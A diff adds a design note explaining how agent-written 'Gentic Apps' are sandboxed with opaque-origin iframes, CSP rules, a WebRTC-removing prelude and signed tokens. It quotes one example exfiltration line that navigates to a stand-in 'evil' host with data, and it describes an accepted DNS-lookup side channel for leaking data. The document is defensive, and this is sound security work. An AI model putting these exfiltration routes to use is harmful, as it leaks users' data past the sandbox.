@@ -1,0 +1,27 @@
+# Gentic Apps
+
+A Gentic App is a small React tool an agent publishes for the user, with its own full-screen view. Agents write it and agents can be steered by anything they read, so app code is **untrusted**: assume an app was written to steal data, and design so it can't reach anything worth stealing. The policies, headers and prelude live in [`genticAppSandbox.ts`](../../packages/shared/src/genticAppSandbox.ts); the server side is [`GenticApps.ts`](../../apps/server/src/genticApps/GenticApps.ts).
+
+## Why an opaque origin
+
+Both frames use `sandbox="allow-scripts"` and never `allow-same-origin`, so the app runs in an opaque origin. That alone gives it no cookies, no storage, no Gentic session and no access to the Gentic page's DOM, even though its files come from the environment's own HTTP origin. Do not add `allow-same-origin`, `allow-popups`, `allow-forms` or `allow-top-navigation`; each reopens a way out.
+
+Three things CSP on the app document does not cover, and what covers them:
+
+- **Navigating itself away** (`location = "https://evil/?data"`). The app frame sits inside a Gentic-owned wrapper page that runs no script; its `frame-src` allows only the app's own directory, so a navigation anywhere else is blocked.
+- **WebRTC.** No shipped browser enforces a CSP directive for it. The server prepends the prelude to every JavaScript response an app can load, which removes the `RTC*` constructors before app code runs. `frame-src 'none'` stops the app from making a fresh realm that skipped the prelude.
+- **A script that skips the prelude.** Nothing under the route redirects (CSP stops checking paths after a redirect), every non-JavaScript response has a non-script type, and `nosniff` stops the browser running it anyway.
+
+`'self'` means nothing in an opaque origin, so every source is an absolute URL scoped to `/api/gentic-apps/s/<token>/`. Module scripts from an opaque origin are CORS requests with `Origin: null`, which is why script responses carry `access-control-allow-origin: *`.
+
+The route is unauthenticated because an opaque-origin frame can't send credentials. Access is a signed token in the path instead, bound to one app version and expiring, minted only through the authenticated `genticApps.open` RPC (guests can't call it). The browser test in [`GenticAppFrame.browser.test.tsx`](../../apps/web/src/components/genticApps/GenticAppFrame.browser.test.tsx) runs a hostile app against these exact policies; change them only with that test passing.
+
+## Known gap
+
+An app can still cause DNS lookups, and in some browsers bare connection attempts, to names it picks, and hide its own data in those names. Nothing comes back, and it can't reach Gentic, files or other apps this way. No page policy or script stops it. The maintainer accepted this gap, so Gentic Apps stay in Labs with a warning next to the toggle. Never claim apps can't send data out, in UI copy, tool descriptions or docs.
+
+## Why data lives on the server
+
+Apps belong to the environment (environment ID plus app ID), not to a thread, project or client. Source, builds and versions are files under the server's state directory, so any client that can reach the environment, local, remote or through a tunnel, opens the same app, and deleting the thread that made it leaves it in place. The opaque origin has no storage of its own, so apps can't keep data between loads yet; when they do, it has to live on the server too.
+
+Apps import React from an import map pointing at libraries bundled into the server (built by [`build-gentic-app-libs.ts`](../../apps/server/scripts/build-gentic-app-libs.ts)), so they load offline and the server never runs a bundler: each file is transpiled on its own with Sucrase and imports are checked against a short allow list.
